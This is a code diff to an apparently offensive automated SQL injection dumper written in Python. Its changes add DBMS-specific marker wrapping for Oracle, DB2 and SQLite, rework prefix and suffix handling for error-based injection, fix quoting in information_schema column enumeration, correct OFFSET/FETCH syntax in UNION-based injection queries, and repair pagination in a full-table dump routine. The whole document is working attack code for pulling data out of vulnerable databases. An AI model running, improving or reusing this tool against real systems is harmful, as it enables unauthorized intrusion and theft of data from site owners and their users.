@@ -605,12 +605,22 @@ class SQLiDumper:
         PostgreSQL → ``CHR(…)||…||(expr)||CHR(…)||…``
         Others → MySQL-style fallback
         """
-        if dbms in ("mysql", "sqlite"):
+        if dbms == "mysql":
             return f"CONCAT(0x{marker_s_hex},{expr},0x{marker_e_hex})"
+        elif dbms == "sqlite":
+            return f"'{marker_s}'||({expr})||'{marker_e}'"
         elif dbms == "mssql":
             # MSSQL: 0x hex literals implicitly convert to varchar
             return f"0x{marker_s_hex}+CAST(({expr}) AS VARCHAR(MAX))+0x{marker_e_hex}"
         elif dbms == "postgresql":
+            chr_s = "||".join(f"CHR({ord(c)})" for c in marker_s)
+            chr_e = "||".join(f"CHR({ord(c)})" for c in marker_e)
+            return f"{chr_s}||({expr})||{chr_e}"
+        elif dbms == "oracle":
+            chr_s = "||".join(f"CHR({ord(c)})" for c in marker_s)
+            chr_e = "||".join(f"CHR({ord(c)})" for c in marker_e)
+            return f"{chr_s}||({expr})||{chr_e}"
+        elif dbms == "db2":
             chr_s = "||".join(f"CHR({ord(c)})" for c in marker_s)
             chr_e = "||".join(f"CHR({ord(c)})" for c in marker_e)
             return f"{chr_s}||({expr})||{chr_e}"
@@ -721,25 +731,12 @@ class SQLiDumper:
         base, params = scanner._parse_url(sqli.url)
         original = params[sqli.parameter][0] if isinstance(params[sqli.parameter], list) else params[sqli.parameter]
         
-        # Determine injection prefix from the payload that originally worked
-        payload_used = sqli.payload_used or ''
-        technique = getattr(sqli, 'technique', '') or ''
-        
-        if payload_used.startswith("'"):
-            prefix = "' AND "
-            suffix = '-- -'
-        elif payload_used.startswith('"'):
-            prefix = '" AND '
-            suffix = '-- -'
-        elif payload_used.lstrip().startswith('AND') or payload_used.lstrip().startswith('('):
-            prefix = ' AND '
-            suffix = '-- -'
-        else:
-            if original.lstrip('-').replace('.', '').isdigit():
-                prefix = ' AND '
-            else:
-                prefix = "' AND "
-            suffix = '-- -'
+        # v5-audit: Use _determine_prefix_suffix (same as union/other methods)
+        # to respect scanner-detected prefix/suffix for parenthesized injections
+        prefix, suffix, _is_replace = self._determine_prefix_suffix(sqli, original)
+        # For error-based we need ' AND ' style, not ' AND 1=2 '
+        # Strip the '1=2' part that _determine_prefix_suffix adds for UNION
+        prefix = prefix.replace(' AND 1=2 ', ' AND ').replace(' AND 1=2', ' AND ')
         
         # Build ordered list of techniques to try
         injections = []
@@ -1167,13 +1164,14 @@ class SQLiDumper:
                         await asyncio.sleep(0.15)
             
             elif sqli.dbms == "mssql":
+                safe_table = table.replace("'", "''")
                 seen = set()
                 for i in range(60):
                     not_in = ",".join(f"'{c}'" for c in seen) if seen else "''"
                     val = await self._error_extract(
                         sqli, session,
                         f"SELECT TOP 1 column_name FROM information_schema.columns "
-                        f"WHERE table_name={table_hex} AND column_name NOT IN ({not_in})"
+                        f"WHERE table_name='{safe_table}' AND column_name NOT IN ({not_in})"
                     )
                     if not val or val in seen:
                         break
@@ -1182,11 +1180,12 @@ class SQLiDumper:
                     await asyncio.sleep(0.15)
             
             elif sqli.dbms == "postgresql":
+                safe_table = table.replace("'", "''")
                 for i in range(60):
                     val = await self._error_extract(
                         sqli, session,
                         f"SELECT column_name FROM information_schema.columns "
-                        f"WHERE table_name={table_hex} LIMIT 1 OFFSET {i}"
+                        f"WHERE table_name='{safe_table}' LIMIT 1 OFFSET {i}"
                     )
                     if not val:
                         break
@@ -1312,7 +1311,7 @@ class SQLiDumper:
                     if rows:
                         # Use first column as filter to get next rows
                         seen = [r.get(columns[0], '') for r in rows]
-                        not_in = f" AND {columns[0]} NOT IN ({','.join(repr(s) for s in seen)})"
+                        not_in = f" AND {columns[0]} NOT IN ({','.join("'" + s.replace(chr(39), chr(39)+chr(39)) + "'" for s in seen)})"
                     val = await self._error_extract(
                         sqli, session,
                         f"SELECT TOP 1 {concat_parts} FROM {table} WHERE 1=1{_nn_and}{not_in}"
@@ -1351,7 +1350,7 @@ class SQLiDumper:
                     val = await self._error_extract(
                         sqli, session,
                         f"SELECT {concat_parts} FROM {table}{_nn_sql} "
-                        f"FETCH FIRST 1 ROWS ONLY OFFSET {offset + row_idx} ROWS"
+                        f"OFFSET {offset + row_idx} ROWS FETCH FIRST 1 ROWS ONLY"
                     )
                     if not val:
                         break
@@ -1654,7 +1653,7 @@ class SQLiDumper:
                     query = (
                         f"{prefix}UNION ALL SELECT {','.join(null_list_copy)} "
                         f"FROM {table}{_nn_sql} "
-                        f"FETCH FIRST 1 ROWS ONLY OFFSET {offset + row_idx} ROWS{suffix}"
+                        f"OFFSET {offset + row_idx} ROWS FETCH FIRST 1 ROWS ONLY{suffix}"
                     )
                     test_params = params.copy()
                     test_params[sqli.parameter] = [self._inject_value(original, query, is_replace)]
@@ -1776,7 +1775,11 @@ class SQLiDumper:
         
         for col_idx in sqli.injectable_columns:
             null_list_copy = null_list.copy()
-            null_list_copy[col_idx] = f"CONCAT(0x{marker_start_hex},{dios_query},0x{marker_end_hex})"
+            # Use DBMS-appropriate marker wrapping
+            null_list_copy[col_idx] = self._dbms_marker_wrap(
+                sqli.dbms, marker_start_hex, marker_end_hex,
+                marker_start_str, marker_end_str, dios_query
+            )
             
             query = f"{prefix}UNION ALL SELECT {','.join(null_list_copy)}{suffix}"
             test_params = params.copy()
@@ -2622,13 +2625,13 @@ class SQLiDumper:
                         empty_pages += 1
                         if empty_pages >= 2:
                             break
-                        break
+                        continue
 
                     # Deduplicate: check if we got the same rows as last page
-                    if table_rows and page_rows:
+                    _prev_first = str(table_rows[-len(page_rows):][0]) if len(table_rows) >= len(page_rows) else None
+                    if _prev_first is not None and page_rows:
                         new_first = str(page_rows[0])
-                        old_first = str(table_rows[0]) if table_rows else ""
-                        if new_first == old_first and len(page_rows) == len(table_rows):
+                        if new_first == _prev_first:
                             logger.debug(f"[FullDump] {table}: pagination loop at row {offset}")
                             break
 
@@ -2680,8 +2683,6 @@ class SQLiDumper:
         # Check if we ran out of time
         elapsed = _time.monotonic() - _start
         if elapsed > time_budget:
-            dumped_tables = [t for t, rows, _, _ in table_results 
-                           if not isinstance(rows, Exception) and isinstance(t, str)]
             remaining_tables = [t for t in tables if t not in dump.data]
             if remaining_tables:
                 dump.raw_dumps.append(
